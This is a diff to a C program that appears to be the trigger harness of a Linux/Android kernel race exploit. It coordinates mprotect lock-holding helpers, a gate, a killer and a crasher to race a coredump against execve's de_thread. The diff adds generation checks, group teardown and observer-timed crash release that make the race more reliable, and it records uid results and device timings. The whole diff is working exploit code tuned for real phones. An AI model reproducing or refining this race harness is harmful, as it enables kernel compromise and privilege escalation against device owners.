@@ -58,6 +58,7 @@
 #include <sys/stat.h>
 
 #include "arm_mode.h"
+#include "stat_line.h"
 #include "handoff_script.h"
 #include "kbuilds.h"
 #include "profile_fields.h"
@@ -85,6 +86,13 @@
  * its inherited descriptors (including the leak child's go-pipe write end)
  * alive, leaving the parent's waitpid hanging. */
 #define HELPER_WAIT_MS 5000
+/* The ordered release's arm/queue waits (timer-core-state-d-hardening-plan
+ * §4): one bound for the killable killer's wait for the second-hold stamp,
+ * the observer's stamp and queue-entry waits, and the slot-0 helper's wake.
+ * The measured d -> h2a is 1-11 us (13T) and 6-783 us (POCO); 50 ms is at
+ * least 60x the worst observed. */
+#define ARM_WAIT_MS 50
+#define ARM_WAIT_NS (ARM_WAIT_MS * 1000000ull)
 /* The lockers' mprotect range.  The hold it buys is the trigger's
  * contention, not a correctness constant; 50,000 (195 MB, the PoC's value)
  * was 10-35 ms per hold, and on 6.1 that stretched the plant's kill past the
@@ -187,7 +195,7 @@ struct child_report
     int ruid, reuid, rsuid;
 };
 
-static _Atomic int g_go, g_stop, g_locker_started, g_locker_cpu;
+static _Atomic int g_go, g_stop, g_locker_started;
 static _Atomic int g_exec_tid, g_target_tgid, g_crash_now;
 static void *g_frag_base;
 static size_t g_frag_len;
@@ -217,7 +225,16 @@ static _Atomic int g_sentinel_pid;
  * scheduled (post g_crash_now) and immediately before the fault.  The exec
  * waits for it instead of guessing a head-start duration. */
 static _Atomic int g_crashing;
-struct plant_ids { int tid, crasher, sentinel, cpu, crasher_cpu; };
+struct plant_ids
+{
+    int tid, crasher, sentinel, cpu, crasher_cpu;
+    int locker0; /* the slot-0 locker (the second hold's issuer in d mode) */
+};
+/* The current plant's slot-0 helper pid (target side) and the plant's
+ * generation, shared with the CLONE_VM helpers (set by run_target before
+ * they are spawned). */
+static _Atomic int g_locker0_pid;
+static _Atomic unsigned g_my_gen;
 /* TIMER_SPRAY_IDLE=1: the spray threads sleep instead of sched_yield in the
  * pre-burst wait, keeping the victim CPU free through the trigger. */
 static int g_spray_idle;
@@ -278,14 +295,16 @@ static int g_avail[TRACE_CPUS], g_n_avail;
 static int g_gate_cpu = -1, g_crash_cpu = -1;
 static int g_wake_cpu = -1;
 /* Gate VMA count.  The hold is the fragmented mprotect walk, and its floor
- * must cover the exec side's queueing; 50,000 matches the QEMU result on the
- * HONOR Image.  The count shrinks on mmap failure because the tool cannot
- * read vm.max_map_count (denied to its uid). */
-#define GATE_VMAS_DEFAULT 50000u
+ * must cover the exec side's queueing and the parent observer's sampling:
+ * the core_state default was widened from 50,000 to 60,000 (matching the
+ * killable value) because the first hold is the pre-exchange 'D' window
+ * (timer-core-state-d-hardening-plan.md §4 Change 4).  The count shrinks on
+ * mmap failure because the tool cannot read vm.max_map_count (denied to its
+ * uid). */
+#define GATE_VMAS_DEFAULT 60000u
 /* The killable ordered release's first hold must cover the exec's arm->execve
  * path, so its default is the 60,000 bound; the measured margins are in
- * external/port/timer-killable-order-2026-12-12/README.md.  core_state keeps
- * 50,000, the value its device gate used. */
+ * external/port/timer-killable-order-2026-12-12/README.md. */
 #define KILLABLE_GATE_VMAS 60000u
 #define GATE_VMAS_FLOOR 4000u
 static unsigned g_gate_vmas = GATE_VMAS_DEFAULT;
@@ -328,8 +347,15 @@ struct plant_stage
      * outside the critical window by construction (a different process). */
     _Atomic unsigned long long t_h1_end;   /* gate: first hold returned */
     _Atomic unsigned long long t_h2_arm;   /* gate: second hold requested */
+    _Atomic unsigned long long t_h2_queued; /* parent: slot-0 helper seen D */
+    _Atomic int h2_queued_wchan_ok;        /* parent: the queue-entry wchan */
+    char h2_queued_wchan[24];
     _Atomic unsigned long long t_h2_end;   /* gate: second hold returned */
     _Atomic unsigned long long h2_hold_us; /* gate: second hold duration */
+    /* Per-plant generation (timer-core-state-d-hardening-plan §3): set by the
+     * parent after the per-plant memset; a helper from an older plant sees a
+     * mismatch and exits without touching this page. */
+    _Atomic unsigned gen;
     _Atomic unsigned long long t_leader_d; /* parent: old main thread 'D' */
     _Atomic unsigned long long t_leader_run; /* parent: old main thread left D */
     _Atomic unsigned long long t_leader_gone; /* parent: takeover comm seen */
@@ -386,6 +412,17 @@ struct plant_stage
     _Atomic int prep_unshared;
 };
 static struct plant_stage *g_stage_page;
+/* The parent's monotonic per-plant generation (never 0, never reused). */
+static unsigned g_plant_gen;
+/* The helper-side generation check: a helper spawned for an older plant must
+ * not act on the next plant's shared page (g_my_gen is set by run_target
+ * before the helper is spawned; the helpers share it by CLONE_VM). */
+static int plant_gen_ok(unsigned my_gen)
+{
+    if (!g_stage_page)
+        return 1;
+    return atomic_load(&g_stage_page->gen) == my_gen;
+}
 
 /* Ordered-release schedule (timer-core-state-ordered-release-plan.md).  The
  * second hold is the one that keeps the crash's write behind the old main
@@ -395,6 +432,8 @@ static struct plant_stage *g_stage_page;
  * killable fallback, timer-h1-arm-plan.md) the first hold's return arms it. */
 #define SCHED_ERR_NO_D 1  /* the leader was never seen blocked on hold 1 */
 #define SCHED_ERR_NO_H2 2 /* the second hold never reached the gate */
+#define SCHED_ERR_H2_NOT_QUEUED 3 /* the second hold's writer never showed D */
+#define SCHED_ERR_LATE_ARM 4      /* t_h2_arm after t_h1_end: hold released */
 static int g_order;
 /* TIMER_ORDER=0 selects the old single-hold shape while keeping the gate on:
  * a bring-up control for the device series, never set by the app. */
@@ -1799,7 +1838,10 @@ static void second_hold(void)
 {
     struct timespec a, b;
     long us;
+    unsigned my_gen = atomic_load(&g_my_gen);
 
+    if (!plant_gen_ok(my_gen))
+        return;
     if (g_stage_page)
     {
         atomic_store(&g_stage_page->arm_stamped, 1);
@@ -1810,7 +1852,7 @@ static void second_hold(void)
     clock_gettime(CLOCK_MONOTONIC, &b);
     us = (long)(b.tv_sec - a.tv_sec) * 1000000 +
          (b.tv_nsec - a.tv_nsec) / 1000;
-    if (g_stage_page)
+    if (g_stage_page && plant_gen_ok(my_gen))
     {
         atomic_store(&g_stage_page->h2_hold_us, (unsigned long long)us);
         atomic_store(&g_stage_page->t_h2_end, now_ns());
@@ -1820,8 +1862,8 @@ static void second_hold(void)
 static int locker_fn(void *x)
 {
     int prot = PROT_NONE;
-    unsigned slot = (unsigned)atomic_fetch_add(&g_locker_cpu, 1);
-    (void)x;
+    unsigned slot = (unsigned)(uintptr_t)x;
+    unsigned my_gen = atomic_load(&g_my_gen);
     {
         int lc = pin_at(pinning_find(&g_layout, "locker"),
                         g_cpus.locker[slot % (unsigned)g_cpus.n_locker],
@@ -1840,7 +1882,7 @@ static int locker_fn(void *x)
     {
         unsigned long long deadline = now_ns() + (HELPER_WAIT_MS * 1000000ull);
 
-        while (!atomic_load(&g_go))
+        while (!atomic_load(&g_go) && plant_gen_ok(my_gen))
         {
             if (now_ns() > deadline)
             {
@@ -1849,6 +1891,8 @@ static int locker_fn(void *x)
             }
             sched_yield();
         }
+        if (!plant_gen_ok(my_gen))
+            _exit(0);
     }
     atomic_fetch_add(&g_locker_started, 1);
     if (g_order)
@@ -1875,11 +1919,13 @@ static int locker_fn(void *x)
             {
                 /* A failed plant's killer stops its helpers; a lingering
                  * waiter would act on the next plant's shared stamps. */
-                if (atomic_load(&g_stop))
+                if (atomic_load(&g_stop) || !plant_gen_ok(my_gen))
                     _exit(0);
                 if (now_ns() > deadline)
                 {
-                    atomic_store(&g_stage_page->sched_err, SCHED_ERR_NO_D);
+                    if (plant_gen_ok(my_gen))
+                        atomic_store(&g_stage_page->sched_err,
+                                     SCHED_ERR_NO_D);
                     atomic_store(&g_stop, 1);
                     _exit(0);
                 }
@@ -1887,11 +1933,11 @@ static int locker_fn(void *x)
             }
             second_hold();
         }
-        while (!atomic_load(&g_stop))
+        while (!atomic_load(&g_stop) && plant_gen_ok(my_gen))
             sched_yield();
         _exit(0);
     }
-    while (!atomic_load(&g_stop))
+    while (!atomic_load(&g_stop) && plant_gen_ok(my_gen))
     {
         unsigned hslot = slot % (unsigned)LOCKERS;
         unsigned long long in = now_ns();
@@ -1902,7 +1948,7 @@ static int locker_fn(void *x)
         if (g_stage_page)
             atomic_store(&g_stage_page->hold[hslot].in, in);
         syscall(SYS_mprotect, g_frag_base, g_frag_len, prot);
-        if (g_stage_page)
+        if (g_stage_page && plant_gen_ok(my_gen))
         {
             atomic_store(&g_stage_page->hold[hslot].out, now_ns());
             atomic_fetch_add(&g_stage_page->hold[hslot].n, 1);
@@ -1914,6 +1960,7 @@ static int locker_fn(void *x)
 static int gate_fn(void *x)
 {
     (void)x;
+    unsigned my_gen = atomic_load(&g_my_gen);
     {
         int gc = pin_request(pinning_find(&g_layout, "gate"), "gate");
 
@@ -1922,8 +1969,10 @@ static int gate_fn(void *x)
                               cpu_alloc_status_name(gc));
         logf("[cpu] gate landed cpu%d\n", gc);
     }
-    while (!atomic_load(&g_gate_go))
+    while (!atomic_load(&g_gate_go) && plant_gen_ok(my_gen))
         sched_yield();
+    if (!plant_gen_ok(my_gen))
+        _exit(0);
     {
         struct timespec a, b;
         long us;
@@ -1941,7 +1990,7 @@ static int gate_fn(void *x)
          * an in-window line for a diagnostic run only (it is a syscall in the
          * remaining window and costs the landing, like TIMER_CRASH_LOG). */
         atomic_store(&g_gate_hold_us, (int)us);
-        if (g_stage_page)
+        if (g_stage_page && plant_gen_ok(my_gen))
         {
             atomic_store(&g_stage_page->gate_hold_us, (unsigned long long)us);
             atomic_store(&g_stage_page->gate_vmas, g_gate_vmas_used);
@@ -1960,7 +2009,7 @@ static int gate_fn(void *x)
         second_hold();
     if (!g_order)
     {
-        while (!atomic_load(&g_stop))
+        while (!atomic_load(&g_stop) && plant_gen_ok(my_gen))
             sched_yield();
         _exit(0);
     }
@@ -1981,7 +2030,7 @@ static int gate_fn(void *x)
      * the core_state race does not apply, but the second hold's walk must
      * outlast the exit lever (timer-h1-arm-plan.md).
      */
-    while (!atomic_load(&g_stop))
+    while (!atomic_load(&g_stop) && plant_gen_ok(my_gen))
         sched_yield();
     _exit(0);
 }
@@ -2003,6 +2052,7 @@ static int sentinel_fn(void *x)
 static int killer_fn(void *x)
 {
     int tid, tgid;
+    unsigned my_gen = atomic_load(&g_my_gen);
     (void)x;
     if (pin_request(pinning_find(&g_layout, "victim"), "killer") < 0)
         _exit(127);
@@ -2011,10 +2061,12 @@ static int killer_fn(void *x)
 
         while (!(tid = atomic_load(&g_exec_tid)))
         {
+            if (!plant_gen_ok(my_gen))
+                _exit(0);
             if (now_ns() > deadline)
             {
                 logf("[!] killer: exec tid timeout; exiting\n");
-                if (g_stage_page)
+                if (g_stage_page && plant_gen_ok(my_gen))
                     atomic_store(&g_stage_page->kill_reason,
                                  TIMER_KILL_TID_TIMEOUT);
                 atomic_store(&g_stop, 1); /* stop the plant's helpers */
@@ -2031,12 +2083,14 @@ static int killer_fn(void *x)
         {
             long r = syscall(SYS_tgkill, tgid, tid, 0);
 
+            if (!plant_gen_ok(my_gen))
+                _exit(0);
             if (r < 0 && errno == ESRCH)
                 break;
             if (now_ns() > deadline)
             {
                 logf("[!] killer: exec tid never vanished; exiting\n");
-                if (g_stage_page)
+                if (g_stage_page && plant_gen_ok(my_gen))
                     atomic_store(&g_stage_page->kill_reason,
                                  TIMER_KILL_TID_NEVER_VANISHED);
                 atomic_store(&g_stop, 1); /* stop the plant's helpers */
@@ -2056,11 +2110,13 @@ static int killer_fn(void *x)
      */
     if (g_order)
     {
-        unsigned long long deadline = now_ns() + 50000000ull;
+        unsigned long long deadline = now_ns() + ARM_WAIT_NS;
         int armed = 0;
 
         while (g_stage_page && !atomic_load(&g_stage_page->t_h2_arm))
         {
+            if (!plant_gen_ok(my_gen))
+                _exit(0);
             if (now_ns() > deadline)
                 break;
             sched_yield();
@@ -2070,7 +2126,7 @@ static int killer_fn(void *x)
         if (!armed)
         {
             logf("[-] killer: second hold not armed; no kill\n");
-            if (g_stage_page)
+            if (g_stage_page && plant_gen_ok(my_gen))
                 atomic_store(&g_stage_page->kill_reason, TIMER_KILL_NO_ARM);
             atomic_store(&g_stop, 1); /* stop the plant's helpers */
             _exit(0);
@@ -2094,7 +2150,27 @@ static int killer_fn(void *x)
                 _exit(0);
             }
         }
+        /* d mode: the second hold's request must have been issued while the
+         * first hold still owned the lock (timer-core-state-d-hardening-plan
+         * §4).  A request stamped after the first hold returned is a cover
+         * miss; fail closed, no kill. */
+        if (g_arm_mode == TIMER_ARM_D && g_stage_page)
+        {
+            unsigned long long arm = atomic_load(&g_stage_page->t_h2_arm);
+            unsigned long long h1 = atomic_load(&g_stage_page->t_h1_end);
+
+            if (h1 && h1 < arm)
+            {
+                logf("[-] killer: second hold after the first hold returned; "
+                     "no kill\n");
+                atomic_store(&g_stage_page->kill_reason, TIMER_KILL_NO_ARM);
+                atomic_store(&g_stop, 1); /* stop the plant's helpers */
+                _exit(0);
+            }
+        }
     }
+    if (!plant_gen_ok(my_gen))
+        _exit(0);
     /* The old exec tid vanished: from here to t_kill is the killer's own
      * dispatch, not the old leader's exit wait. */
     if (g_stage_page)
@@ -2126,6 +2202,7 @@ static int killer_fn(void *x)
 static int crasher_fn(void *x)
 {
     (void)x;
+    unsigned my_gen = atomic_load(&g_my_gen);
     /* Named so the parent can find the dumper to kill (TIMER_KILL_DUMP). */
     prctl(PR_SET_NAME, "ycrasher", 0, 0, 0);
     /* The rendezvous gate wants the crash to happen while the exec is still
@@ -2176,7 +2253,7 @@ static int crasher_fn(void *x)
          * delivered promptly; the process dies in do_coredump. */
         unsigned long long deadline = now_ns() + (HELPER_WAIT_MS * 1000000ull);
 
-        while (now_ns() < deadline)
+        while (now_ns() < deadline && plant_gen_ok(my_gen))
         {
             sched_yield();
         }
@@ -2184,7 +2261,7 @@ static int crasher_fn(void *x)
     }
     else
     {
-        while (!atomic_load(&g_crash_now))
+        while (!atomic_load(&g_crash_now) && plant_gen_ok(my_gen))
             sched_yield();
     }
     /* The log must not add syscalls here: the crash has to beat de_thread's
@@ -2206,16 +2283,31 @@ static int crasher_fn(void *x)
     return 0;
 }
 
-static int spawn_vm_helper(int (*fn)(void *))
+static int spawn_vm_helper_arg(int (*fn)(void *), void *arg)
 {
     void *st = mmap(NULL, HELPER_STACK, PROT_READ | PROT_WRITE,
                     MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (st == MAP_FAILED)
         return -1;
-    int p = clone(fn, (char *)st + HELPER_STACK, CLONE_VM | SIGCHLD, NULL);
+    int p = clone(fn, (char *)st + HELPER_STACK, CLONE_VM | SIGCHLD, arg);
     if (p < 0)
         munmap(st, HELPER_STACK);
     return p;
+}
+
+static int spawn_vm_helper(int (*fn)(void *))
+{
+    return spawn_vm_helper_arg(fn, NULL);
+}
+
+/* One plant's teardown: the target's process group holds every helper
+ * (spawn_vm_helper children inherit T's pgid; setpgid is done by both T and
+ * the parent right after fork).  Kill the group so a failed or aborted plant
+ * leaves no gate/locker/crasher helper spinning on the shared page. */
+static void plant_kill_group(pid_t t)
+{
+    (void)kill(-t, SIGKILL);
+    (void)kill(t, SIGKILL);
 }
 
 static void *exec_thread(void *x)
@@ -2266,6 +2358,7 @@ static void *exec_thread(void *x)
         ids.sentinel = atomic_load(&g_sentinel_pid);
         ids.cpu = g_exec_cpu;
         ids.crasher_cpu = atomic_load(&g_crasher_cpu);
+        ids.locker0 = atomic_load(&g_locker0_pid);
         atomic_store(&g_exec_tid, ids.tid);
         if (write(g_tid_w, &ids, sizeof(ids)) != sizeof(ids))
             _exit(122);
@@ -2403,6 +2496,11 @@ static void run_target(void)
 {
     pthread_t th;
     sigset_t set;
+    /* The target leads its own process group so the parent can tear down the
+     * CLONE_VM helpers with it (timer-core-state-d-hardening-plan §3). */
+    (void)setpgid(0, 0);
+    atomic_store(&g_my_gen,
+                 g_stage_page ? atomic_load(&g_stage_page->gen) : 0);
     atomic_store(&g_target_tgid, (int)getpid());
     {
         if (g_leader_away)
@@ -2416,8 +2514,14 @@ static void run_target(void)
     if (g_gate_env && prepare_gate_range())
         _exit(117);
     for (int i = 0; i < LOCKERS; i++)
-        if (spawn_vm_helper(locker_fn) < 0)
+    {
+        int p = spawn_vm_helper_arg(locker_fn, (void *)(uintptr_t)i);
+
+        if (p < 0)
             _exit(111);
+        if (i == 0)
+            atomic_store(&g_locker0_pid, p);
+    }
     if (g_gate_env && spawn_vm_helper(gate_fn) < 0)
         _exit(115);
     if (TRIGGER == TRIGGER_CORE_STATE)
@@ -2522,18 +2626,21 @@ static long now_ms(void)
     return (long)ts.tv_sec * 1000 + ts.tv_nsec / 1000000;
 }
 
-/* The task-state letter from /proc/<pid>/stat, or 0.  The dump-kill arm reads
- * it for the sentinel: a 'D' after the zap is the TASK_UNINTERRUPTIBLE block in
- * exit_mm waiting for coredump_finish. */
-static int task_state(int pid)
+/* The task-state letter and comm from ONE /proc/<pid>/stat read, or 0 on a
+ * read/parse failure.  The comm (between the first '(' and the last ')') is
+ * this sample's comm: the D-phase witness must not be a second, later read
+ * (timer-core-state-d-hardening-plan §5 / RC4). */
+static int task_state_comm(int pid, char *comm, size_t comm_n)
 {
     char path[48], buf[512];
-    int fd, st = 0;
+    int fd;
     ssize_t n;
-    char *p;
+    char st = 0;
 
+    if (comm && comm_n)
+        comm[0] = 0;
     snprintf(path, sizeof path, "/proc/%d/stat", pid);
-    fd = open(path, O_RDONLY);
+    fd = open(path, O_RDONLY | O_CLOEXEC);
     if (fd < 0)
         return 0;
     n = read(fd, buf, sizeof buf - 1);
@@ -2541,24 +2648,34 @@ static int task_state(int pid)
     if (n <= 0)
         return 0;
     buf[n] = 0;
-    p = strrchr(buf, ')');
-    if (p && p[1] == ' ' && p[2])
-        st = (unsigned char)p[2];
-    return st;
+    if (!timer_stat_parse(buf, &st, comm, comm_n))
+        return 0;
+    return (unsigned char)st;
 }
 
-/* task_state plus the thread's cumulative user+system ticks (USER_HZ).  Used
- * only by the observer histogram: an 'R' sample with a positive tick delta
- * means the task ran during the window, a flat one that it was merely
- * runnable.  The stat fields after the comm are fixed: state is field 3, utime
+/* The task-state letter from /proc/<pid>/stat, or 0.  The dump-kill arm reads
+ * it for the sentinel: a 'D' after the zap is the TASK_UNINTERRUPTIBLE block in
+ * exit_mm waiting for coredump_finish. */
+static int task_state(int pid)
+{
+    return task_state_comm(pid, NULL, 0);
+}
+
+/* task_state_comm plus the thread's cumulative user+system ticks (USER_HZ):
+ * the observer's one sample per loop (state, comm and ticks from the same
+ * read).  The stat fields after the comm are fixed: state is field 3, utime
  * 14 and stime 15. */
-static int task_state_times(int pid, unsigned long long *ticks)
+static int task_state_times(int pid, char *comm, size_t comm_n,
+                            unsigned long long *ticks)
 {
     char path[48], buf[512];
     int fd, st = 0;
     ssize_t n;
     char *p;
+    char c = 0;
 
+    if (comm && comm_n)
+        comm[0] = 0;
     *ticks = 0;
     snprintf(path, sizeof path, "/proc/%d/stat", pid);
     fd = open(path, O_RDONLY | O_CLOEXEC);
@@ -2572,7 +2689,9 @@ static int task_state_times(int pid, unsigned long long *ticks)
     p = strrchr(buf, ')');
     if (!p || p[1] != ' ' || !p[2])
         return 0;
-    st = (unsigned char)p[2];
+    if (!timer_stat_parse(buf, &c, comm, comm_n))
+        return 0;
+    st = (unsigned char)c;
     {
         unsigned long long v[12];
         char *q = p + 3; /* past ") " and the state letter */
@@ -2638,31 +2757,17 @@ static int obs_wchan(int pid, char *buf, size_t n)
     return 1;
 }
 
-/* The tgid's comm == "yexec": de_thread()'s pid exchange has happened (the
- * takeover's comm).  Returns 1 for yexec, 0 for a readable non-yexec comm,
- * -1 when the read failed.  Used for the observer's D-phase classification
- * and the exchange observation. */
-static int task_comm_yexec(int pid)
-{
-    char path[48], buf[32];
-    int fd;
-    ssize_t n;
-
-    snprintf(path, sizeof path, "/proc/%d/comm", pid);
-    fd = open(path, O_RDONLY);
-    if (fd < 0)
-        return -1;
-    n = read(fd, buf, sizeof buf - 1);
-    close(fd);
-    if (n <= 0)
-        return -1;
-    buf[n] = 0;
-    return strncmp(buf, "yexec", 5) == 0 ? 1 : 0;
-}
-
 struct kill_args { int target; int crasher; int sentinel; };
 
-struct leader_obs { int target; int crasher; int hist; int spin; };
+struct leader_obs
+{
+    int target;
+    int crasher;
+    int locker0; /* the slot-0 helper (the second hold's writer) */
+    int hist;
+    int spin;
+    int landed;  /* the observer's pinned CPU, -1 = unpinned (for the log) */
+};
 
 /* The ordered release's process-table observations, done by the parent (a
  * different process: none of this is in the critical window).  'D' means the
@@ -2678,6 +2783,105 @@ struct leader_obs { int target; int crasher; int hist; int spin; };
  * shared page for the run record and the checker. */
 static _Atomic int g_obs_stop;
 
+/* A spare verified CPU for the observer (not the victim, logger, gate, crash
+ * or a locker); -1 when none is free (the observer stays unpinned). */
+static int pick_observer_cpu(void)
+{
+    unsigned used = 0;
+
+    if (g_cpus.victim >= 0 && g_cpus.victim < 32)
+        used |= 1u << g_cpus.victim;
+    if (g_cpus.log >= 0 && g_cpus.log < 32)
+        used |= 1u << g_cpus.log;
+    if (g_gate_cpu >= 0 && g_gate_cpu < 32)
+        used |= 1u << g_gate_cpu;
+    if (g_crash_cpu >= 0 && g_crash_cpu < 32)
+        used |= 1u << g_crash_cpu;
+    for (int i = 0; i < g_cpus.n_locker; i++)
+        if (g_cpus.locker[i] >= 0 && g_cpus.locker[i] < 32)
+            used |= 1u << g_cpus.locker[i];
+    for (int i = 0; i < g_n_avail; i++)
+    {
+        int c = g_avail[i];
+
+        if (c >= 0 && c < 32 && !(used & (1u << c)))
+            return c;
+    }
+    return -1;
+}
+
+/* Release the crasher on the observed second-hold queue entry
+ * (timer-core-state-d-hardening-plan §4): after the arm stamp appears, require
+ * the stamp before the first hold's return (the timing precondition) and the
+ * slot-0 helper in state 'D' (its writer waiter is in the rwsem wait list
+ * behind the leader's read).  Every failure fails closed: SCHED_ERR_* is
+ * recorded and no crash is sent. */
+static void observer_release_crash(struct leader_obs *o)
+{
+    struct plant_stage *pg = g_stage_page;
+    unsigned long long t0, arm = 0, h1;
+
+    if (!pg)
+        return;
+    t0 = now_ns();
+    while (now_ns() - t0 < ARM_WAIT_NS)
+    {
+        arm = atomic_load(&pg->t_h2_arm);
+        if (arm)
+            break;
+    }
+    if (!arm)
+    {
+        atomic_store(&pg->sched_err, SCHED_ERR_NO_H2);
+        return;
+    }
+    h1 = atomic_load(&pg->t_h1_end);
+    if (h1 && h1 < arm)
+    {
+        atomic_store(&pg->sched_err, SCHED_ERR_LATE_ARM);
+        return;
+    }
+    if (o->locker0 <= 0)
+    {
+        atomic_store(&pg->sched_err, SCHED_ERR_H2_NOT_QUEUED);
+        return;
+    }
+    {
+        unsigned long long t1 = now_ns();
+        int queued = 0;
+
+        while (now_ns() - t1 < ARM_WAIT_NS)
+        {
+            int s = task_state(o->locker0);
+
+            if (s == 'D')
+            {
+                queued = 1;
+                break;
+            }
+            if (!s)
+                break; /* the helper vanished: fail closed */
+        }
+        if (!queued)
+        {
+            atomic_store(&pg->sched_err, SCHED_ERR_H2_NOT_QUEUED);
+            return;
+        }
+        atomic_store(&pg->t_h2_queued, now_ns());
+    }
+    {
+        char wb[24];
+
+        if (obs_wchan(o->locker0, wb, sizeof wb))
+        {
+            memcpy(pg->h2_queued_wchan, wb, sizeof wb);
+            atomic_store(&pg->h2_queued_wchan_ok, 1);
+        }
+    }
+    atomic_store(&pg->t_crash_flag, now_ns());
+    (void)kill(o->crasher, SIGSEGV);
+}
+
 static void *leader_observer(void *x)
 {
     struct leader_obs *o = x;
@@ -2686,58 +2890,56 @@ static void *leader_observer(void *x)
     int seen_exec_d = 0;
     unsigned long long exec_d_deadline = 0;
     int hist = o->hist, spin = o->spin;
-    int hist_gone = 0;   /* the histogram's own pid-exchange read */
+    int hist_gone = 0;   /* the histogram's own pid-exchange latch */
     int last_bucket = -1; /* the last letter recorded in obs_tr */
     int last_ph = -1;    /* the phase of the last sample (streak detection) */
     int cpu_seen[2] = {0, 0};
     unsigned long long last_ts = 0;
+    int oc;
 
+    oc = pick_observer_cpu();
+    if (oc >= 0 && pin_cpu(oc, "observer") == 0)
+        o->landed = oc;
+    else
+        o->landed = -1;
     if (hist && g_stage_page)
         atomic_store(&g_stage_page->obs_hist, 1);
     while (!atomic_load(&g_obs_stop))
     {
-        /* The histogram's own sample.  It runs before the arm block so it also
-         * covers the phases the arm block stops sampling (after the leader's
-         * read is released, before the pid exchange), and it keeps its own
-         * pid-exchange read so the phase label is this sample's.  It never
-         * touches seen_d/seen_gone: the arm's observation order, its stamps
-         * and its release are unchanged. */
+        char comm[32];
+        unsigned long long ts, ticks = 0;
+        int st, yexec, y;
+
+        /* One /proc/<T>/stat read per loop: state, comm and ticks from the
+         * same sample.  The phase witness (arm block) and the histogram's
+         * phase label are this sample's comm; the exchange latch below is
+         * monotonic. */
+        ts = now_ns();
+        st = task_state_times(T, comm, sizeof comm, &ticks);
+        yexec = strcmp(comm, "yexec") == 0;
+        y = g_obs_post ? 1 : yexec;
+        if (!seen_gone && yexec)
+        {
+            seen_gone = 1;
+            if (g_stage_page)
+                atomic_store(&g_stage_page->t_leader_gone, ts);
+        }
         if (hist && g_stage_page)
         {
             struct plant_stage *pg = g_stage_page;
-            unsigned long long ts, cpu;
             unsigned ph;
-            int st, b;
+            int b;
 
-            if (!hist_gone)
-            {
-                char cpath[48], cbuf[32];
-                int cfd, cn;
-
-                snprintf(cpath, sizeof cpath, "/proc/%d/comm", T);
-                cfd = open(cpath, O_RDONLY | O_CLOEXEC);
-                if (cfd >= 0)
-                {
-                    cn = (int)read(cfd, cbuf, sizeof cbuf - 1);
-                    close(cfd);
-                    if (cn > 0)
-                    {
-                        cbuf[cn] = 0;
-                        if (!strncmp(cbuf, "yexec", 5))
-                            hist_gone = 1;
-                    }
-                }
-            }
-            ts = now_ns();
-            st = task_state_times(T, &cpu);
+            if (yexec)
+                hist_gone = 1;
             b = obs_bucket(st);
             ph = hist_gone ? 1u : 0u;
             if (!cpu_seen[ph])
             {
                 cpu_seen[ph] = 1;
-                atomic_store(&pg->obs_cpu[ph][0], cpu);
+                atomic_store(&pg->obs_cpu[ph][0], ticks);
             }
-            atomic_store(&pg->obs_cpu[ph][1], cpu);
+            atomic_store(&pg->obs_cpu[ph][1], ticks);
             if (!atomic_load(&pg->obs_t_first))
                 atomic_store(&pg->obs_t_first, ts);
             if (last_ts && ts - last_ts > atomic_load(&pg->obs_max_gap))
@@ -2773,8 +2975,7 @@ static void *leader_observer(void *x)
 
                         if (obs_wchan(T, w2, sizeof w2))
                         {
-                            memcpy(pg->obs_post2_wchan, w2,
-                                   sizeof w2);
+                            memcpy(pg->obs_post2_wchan, w2, sizeof w2);
                             atomic_store(&pg->obs_post2_wchan_ok, 1);
                         }
                     }
@@ -2798,86 +2999,36 @@ static void *leader_observer(void *x)
         }
         if (!seen_d)
         {
-            int st = task_state(T);
-
             if (st == 'D' && !g_obs_no_d)
             {
+                int armed = 0;
+
                 seen_d = 1;
                 if (g_stage_page)
                 {
-                    /* The phase is a fact the observer can read now: the
-                     * takeover's "yexec" comm means the pid exchange already
-                     * happened (the death exit_mm); only an explicit
-                     * non-yexec comm is a pre-exchange D.  A failed read is
-                     * not evidence of pre (conservative: post).  The exchange
-                     * latch (seen_gone) is consulted too so a comm that
-                     * changed away from "yexec" after a successful exec cannot
-                     * turn a post-exchange D into pre. */
-                    int y = g_obs_post ? 1 : task_comm_yexec(T);
+                    /* The phase is a fact of this sample: the takeover's
+                     * "yexec" comm means the pid exchange already happened;
+                     * only a readable non-yexec comm with the latch clear is
+                     * a pre-exchange D.  A failed read is post. */
                     int phase = timer_d_phase_probe(seen_gone, y);
 
-                    atomic_store(&g_stage_page->t_leader_d, now_ns());
+                    atomic_store(&g_stage_page->t_leader_d, ts);
                     atomic_store(&g_stage_page->d_phase, phase);
-                    /* The killable d arm fires only on a proven pre-exchange
-                     * D (timer-d-arm-phase-check-plan.md); the core_state
-                     * trigger keeps its old arming until its own slice. */
-                    if (TRIGGER != TRIGGER_CORE_STATE &&
-                        timer_d_arm_ok(g_arm_mode, phase))
+                    /* Both triggers arm only on a proven pre-exchange D
+                     * (timer-d-arm-phase-check-plan.md; the core_state
+                     * hardening plan §2; core_state's arm is always d). */
+                    if (timer_d_arm_ok(g_arm_mode, phase))
+                    {
                         atomic_store(&g_stage_page->h2_go, 1);
-                }
-                /* Gate the crash on the second gate's stamp (t_h2_arm,
-                 * stored just before its mprotect): the crash's coredump
-                 * write must be behind the second hold in the wait list.  The
-                 * stamp establishes that the second gate has begun; the 1 ms
-                 * guard covers the two kernel preludes (the gate's mprotect
-                 * entry vs the kill's signal delivery + do_coredump) and any
-                 * preemption of the gate between its stamp and its syscall.
-                 * The upper bound (crash before Z) is tens of ms away, so the
-                 * guard is free on the late side.  The
-                 * signal is a core-dumping one, so do_coredump takes the
-                 * write lock directly -- no fault-handler read.  Without the
-                 * stamp, fail closed: no crash rather than one ahead of the
-                 * second hold.  Core_state only: the killable trigger has no
-                 * crasher and its killer gates on t_h2_arm itself; running
-                 * this wait there would time out on an h1-armed plant (the
-                 * stamp follows h1, not the D) and record a false NO_H2. */
-                if (o->crasher > 0)
-                {
-                    unsigned long long t0 = now_ns();
-                    int stamped = 0;
-
-                    if (g_stage_page)
-                    {
-                        while (now_ns() - t0 < 200000000ull)
-                        {
-                            if (atomic_load(&g_stage_page->t_h2_arm))
-                            {
-                                stamped = 1;
-                                break;
-                            }
-                        }
-                    }
-                    if (!stamped)
-                    {
-                        if (g_stage_page)
-                            atomic_store(&g_stage_page->sched_err,
-                                         SCHED_ERR_NO_H2);
-                    }
-                    else
-                    {
-                        usleep(1000);
-                        if (g_stage_page)
-                            atomic_store(&g_stage_page->t_crash_flag,
-                                         now_ns());
-                        (void)kill(o->crasher, SIGSEGV);
